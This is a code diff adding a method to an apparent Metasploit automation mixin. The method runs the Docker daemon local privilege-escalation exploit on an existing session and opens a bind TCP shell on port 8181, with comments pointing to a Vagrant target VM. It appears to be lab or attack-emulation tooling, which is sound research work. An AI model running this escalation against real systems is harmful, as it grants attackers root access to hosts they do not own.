@@ -106,6 +106,20 @@ class MsfModuleMixin:
 
         return self.get_session_id(result, rhost)
 
+    def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
+        # Local privesc: the session user must be able to reach the docker socket
+        # (see vagrant/target/linux-up-down-script/up-docker.sh). Payload/arch mirror
+        # the overlayfs privesc and may need tuning on the VM.
+        result = self.run_module(
+                        module_type = 'exploit',
+                        module_name = 'linux/local/docker_daemon_privilege_escalation',
+                        module_params = {'SESSION': session_id},
+                        payload_name = 'linux/x86/shell/bind_tcp',
+                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
+                )
+
+        return self.get_session_id(result, rhost)
+
     def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
         self.run_module(
                         module_type = 'post',
